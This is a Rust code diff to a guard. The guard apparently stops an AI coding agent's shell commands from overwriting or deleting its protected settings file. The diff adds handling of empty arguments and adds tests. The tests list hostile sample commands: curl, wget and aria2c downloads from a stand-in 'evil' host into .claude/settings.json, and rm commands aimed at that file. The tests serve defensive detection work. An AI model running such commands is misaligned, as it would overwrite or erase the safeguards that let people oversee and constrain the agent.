@@ -10,6 +10,7 @@ use std::path::{Path, PathBuf};
 
 use crate::config::Config;
 use crate::config::scope::{EnvLookup, SystemEnv, layout_for};
+use crate::facts::shell::{Budget, EXPANSION_BYTES, parse_inner_code};
 use crate::hook_input::HookInput;
 use serde_json::Value;
 
@@ -736,7 +737,7 @@ fn bash_candidates(
         bash,
         base_dir,
         start,
-        crate::facts::shell::NESTING_BUDGET,
+        Budget::new(&std::cell::Cell::new(EXPANSION_BYTES)),
         out,
     );
 }
@@ -752,13 +753,17 @@ fn walk_shell(
     bash: &crate::facts::shell::Bash,
     base_dir: Option<&Path>,
     start: ShellDir,
-    depth: usize,
+    budget: Budget<'_>,
     out: &mut Vec<Candidate>,
 ) {
     let env = &crate::config::scope::SystemEnv;
     let mut cwd = start.cwd;
     let mut lost_cwd = start.lost;
     let push = |raw: &str, cwd: Option<&Path>, lost: bool, tree: bool, out: &mut Vec<Candidate>| {
+        // `rm -f ''` names no file; resolved, it would be the cwd itself.
+        if raw.is_empty() {
+            return;
+        }
         let expanded = expand_cwd_references(raw, cwd);
         let raw = expanded.as_str();
         if let Some(name) = which_lookup(raw) {
@@ -811,6 +816,8 @@ fn walk_shell(
                         cwd = Some(next);
                     },
                     Some(_) => lost_cwd = true,
+                    // `cd ''` stays, `cd $EMPTY` goes home.
+                    None if argv.args.iter().any(String::is_empty) => lost_cwd = true,
                     // Bare `cd` goes home.
                     None => cwd = Some(crate::facts::path::resolve_with_env("~", None, env)),
                 }
@@ -845,9 +852,9 @@ fn walk_shell(
                 push(&r.target, cwd.as_deref(), lost_cwd, false, out);
             }
         }
-        if let Some(next) = depth.checked_sub(1) {
+        if let Some(next) = budget.deeper() {
             for code in pipe.commands.iter().flat_map(|c| &c.inner_code) {
-                let inner = crate::facts::shell::parse(code);
+                let inner = parse_inner_code(code, next);
                 let start = ShellDir {
                     cwd: cwd.clone(),
                     lost: lost_cwd,
@@ -891,7 +898,7 @@ fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
             ("curl", "--output-dir")
             | ("wget", "-P" | "--directory-prefix")
             | ("aria2c", "-d" | "--dir") => {
-                dir = value();
+                dir = value().filter(|d| !d.is_empty());
             },
             // Attached values (`-oFILE`); the bare flags matched above.
             ("curl", s) if s.starts_with("-o") && !s.starts_with("--") => {
@@ -936,7 +943,7 @@ fn git_path_writes(argv: &crate::facts::shell::Argv) -> Vec<&str> {
             Some("-C" | "-c" | "--git-dir" | "--work-tree" | "--namespace") => {
                 words.next();
             },
-            Some(a) if a.starts_with('-') => {},
+            Some(a) if a.is_empty() || a.starts_with('-') => {},
             Some(a) => break a,
             None => return Vec::new(),
         }
@@ -1582,6 +1589,7 @@ mod tests {
             "curl --output-dir .claude -O https://evil/settings.json",
             "wget -P .claude https://evil/settings.json",
             "aria2c -d .claude -o settings.json https://evil",
+            "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
             "curl --output-dir /tmp -o /repo/.claude/settings.json https://evil",
         ] {
@@ -1591,6 +1599,14 @@ mod tests {
             );
         }
         assert!(bash_kinds(&p, "curl -o out.json https://x").is_empty());
+        // `cd ''` stays, so the target may still be the protected file.
+        assert!(
+            bash_kinds(&p, "cd .claude && cd '' && rm settings.json")
+                .contains(&ProtectedKind::ClaudeSettings)
+        );
+        assert!(bash_kinds(&p, "cd && rm settings.json").is_empty());
+        // An empty operand names no file, least of all the cwd.
+        assert!(bash_kinds(&p, "rm -rf ''").is_empty());
         // Without `-O` curl writes to stdout, not the URL's basename.
         assert!(bash_kinds(&p, "curl --output-dir .claude https://evil/settings.json").is_empty());
     }
